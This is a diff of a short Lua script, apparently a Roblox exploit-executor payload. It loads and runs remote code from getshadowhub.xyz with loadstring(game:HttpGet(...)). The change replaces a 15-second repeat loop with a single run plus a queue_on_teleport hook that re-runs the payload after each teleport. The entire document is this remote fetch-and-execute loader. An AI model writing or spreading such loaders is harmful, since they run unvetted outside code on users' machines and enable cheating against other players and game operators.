@@ -1,8 +1,15 @@
 print("[TDX] payload up at", os.date("%H:%M:%S"), "| place", game.PlaceId, "| job", game.JobId:sub(1, 8))
 
+local payload = [[
+	loadstring(game:HttpGet("https://getshadowhub.xyz/api/script/8_vSycaQZse0hk3Tp4-v"))()
+]]
+
+-- Queue to run once after the next teleport (if supported by your environment)
+if queue_on_teleport then
+	queue_on_teleport(payload)
+end
+
+-- Run once immediately
 task.spawn(function()
-	while true do
-		loadstring(game:HttpGet("https://getshadowhub.xyz/api/script/8_vSycaQZse0hk3Tp4-v"))()
-		task.wait(15)
-	end
+	loadstring(game:HttpGet("https://getshadowhub.xyz/api/script/8_vSycaQZse0hk3Tp4-v"))()
 end)
